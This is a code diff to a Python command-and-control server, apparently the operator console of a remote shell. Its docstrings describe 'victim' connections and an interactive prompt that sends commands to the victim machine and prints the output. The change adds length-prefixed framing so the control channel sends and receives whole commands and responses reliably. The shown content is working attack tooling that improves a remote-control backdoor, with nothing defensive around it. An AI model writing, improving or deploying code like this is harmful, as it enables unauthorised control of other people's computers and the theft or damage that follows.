@@ -55,19 +55,19 @@ def accept_connections() -> None:
 
 def handle_client(client: socket.socket, addr: tuple) -> None:
     """Handle a single victim connection.
-    
+
     Performs the handshake with the victim and then delegates to the
     command loop for sending and receiving commands.
-    
+
     Args:
         client: The client socket connection
         addr: The client's (ip, port) address
-        
+
     Returns:
         None - runs until client disconnects or interrupt
     """
-    print(f"\n[+] Connection established from: {addr}")
-    handshake = client.recv(1024).decode("ascii").strip()
+    print(f"\n[+] Connection established from: {format_connection_info(addr)}")
+    handshake = _recv_frame(client).decode("ascii").strip()
 
     if handshake == "1":
         start_command_session(client)
@@ -76,36 +76,61 @@ def handle_client(client: socket.socket, addr: tuple) -> None:
         client.close()
 
 
+def _recv_exact(client: socket.socket, n: int) -> bytes:
+    """Read exactly n bytes from the socket, blocking until all arrive."""
+    chunks: list[bytes] = []
+    received = 0
+    while received < n:
+        chunk = client.recv(n - received)
+        if not chunk:
+            raise ConnectionError("client closed")
+        chunks.append(chunk)
+        received += len(chunk)
+    return b"".join(chunks)
+
+
+def _recv_frame(client: socket.socket) -> bytes:
+    """Read one length-prefixed frame (4-byte big-endian length + payload)."""
+    header = _recv_exact(client, 4)
+    length = int.from_bytes(header, "big")
+    return _recv_exact(client, length)
+
+
+def _send_frame(client: socket.socket, payload: bytes) -> None:
+    """Send one length-prefixed frame (4-byte big-endian length + payload)."""
+    client.sendall(len(payload).to_bytes(4, "big") + payload)
+
+
 def start_command_session(client: socket.socket) -> None:
     """Start interactive command session with victim.
-    
+
     Enters a loop where the operator can type commands that are
     sent to the victim machine via TCP. Results are received and
     displayed to the operator.
-    
+
     The session ends when:
-      - Operator presses Ctrl+C (KeyboardInterrupt)  
+      - Operator presses Ctrl+C (KeyboardInterrupt)
       - Client closes connection (ConnectionError)
       - No more data available
-      
+
     Args:
         client: The client socket to use for communication
     """
     while True:
         try:
             command = input(f"\nJet@cmd >>  ").strip()
-            
+
             if not command:
                 continue
-                
-            client.send(command.encode("ascii"))
-            response = client.recv(4096)
+
+            _send_frame(client, command.encode("ascii"))
+            response = _recv_frame(client)
             print(response.decode("utf-8", errors="replace"))
-            
+
         except KeyboardInterrupt:
             print("\n[!] Disconnecting client.")
             break
-            
+
         except ConnectionError:
             print("\n[-] Client disconnected.")
             break
